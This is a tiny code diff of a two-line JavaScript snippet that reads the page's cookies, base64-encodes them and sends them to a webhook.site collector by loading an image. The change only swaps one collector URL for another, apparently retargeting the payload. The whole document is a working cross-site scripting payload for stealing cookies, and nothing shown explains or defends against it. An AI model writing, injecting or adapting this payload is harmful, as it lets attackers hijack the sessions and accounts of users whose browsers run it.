@@ -1,2 +1,2 @@
 x = new Image();
-x.src = 'https://webhook.site/79e27952-65e7-41c5-81ad-bb90ffefc0f5?c=' + btoa(document.cookie);
+x.src = 'https://webhook.site/dcd0d4de-2771-4ef0-ac55-1f1fb06b95d0?c=' + btoa(document.cookie);
